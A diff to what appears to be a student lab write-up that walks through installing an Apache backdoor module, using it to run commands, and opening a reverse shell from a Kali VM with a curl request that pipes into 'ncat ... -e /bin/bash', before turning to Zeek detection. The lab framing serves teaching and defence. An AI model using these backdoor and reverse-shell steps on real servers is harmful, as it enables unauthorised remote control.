@@ -30,12 +30,60 @@ and extract the rootkit using 7z:
 
 ![image](https://github.com/user-attachments/assets/2de0a15b-801c-4f65-a58a-2f90de849b6e)
 
-Switch to root with ```sudo -i``` then change to the ```Apache-rootkit``` with ```cd /tmp/Apache-rootkit```
+Compile the rootkit with ```sudo apxs -c -i mod_authg.c```
 
-![image](https://github.com/user-attachments/assets/23134475-5133-438c-90b8-c0bd7af865c0)
+![image](https://github.com/user-attachments/assets/5aa06a5c-6e6c-49fa-a746-101162227d26)
 
-Then edit ```/etc/apache2/apache.conf``` and add these lines:
+Now modify ```/etc/apache2/apache2.conf``` and add the following lines:
 
-![image](https://github.com/user-attachments/assets/85d1047f-4f38-431e-b863-f876ce610346)
+![image](https://github.com/user-attachments/assets/f29f9097-cb10-42cc-8696-b398d5120fc8)
 
-save and quit, restart apache
+save, quit, and ```sudo systemctl restart apache2```
+
+Now install **lynx** with ```sudo apt install lynx```
+
+And do a test with ```lynx -mime_header http://localhost/authg?c=id```
+
+Your result should look something like this:
+
+## Deliverable #1: Submit a screenshot showing your results similar to the screenshot below.
+
+![image](https://github.com/user-attachments/assets/932ac0df-eb98-43c0-8f25-f27c84e535de)
+
+From the Kali VM, enter the following command: ```curl http://(your-ubuntu-ip)/authg?c=hostname```
+
+The result should display the Ubuntu VM's hostname
+
+![image](https://github.com/user-attachments/assets/163a8417-69c3-4f73-91b5-800e2f9dc388)
+
+# Part #2 - Shell Access using Apache Backdoor
+
+On the Kali VM, open a new terminal and enter ```nc -vnlp 5555```
+
+![image](https://github.com/user-attachments/assets/e61a5fb2-a150-48ee-afde-1d8aa77c0726)
+
+Open another terminal and enter ```curl http://(ubuntu-ip-address)/authg?c='/bin/sh|%20ncat%20(kali-ip-address)%205555%20-e%20/bin/bash'```
+
+![image](https://github.com/user-attachments/assets/d25875c5-6a45-4342-a7c7-f7978eb3e24b)
+
+Don't forget to substitute in your own IP addresses!
+
+You should see that you now have a connection to the Ubuntu system
+
+![image](https://github.com/user-attachments/assets/89be37c4-2f21-4965-a7f1-c98f4072a53a)
+
+Using the shell access you have now gained; run the whoami and ls commands.
+
+I ran ```ip a``` as well, to make sure that I was on the Ubuntu host's IP (10.0.5.6)
+
+## Deliverable #2: Submit a screenshot showing your results of the commands above.
+
+![image](https://github.com/user-attachments/assets/598c463b-066b-45a0-8206-18c5e309ee41)
+
+# Part #3 - Zeek to Save the Day
+
+Use your Zeek instance to find the malicious communications that were done in the previous tasks.
+
+To make this easier, I started a capture, and repeated these steps.
+
+
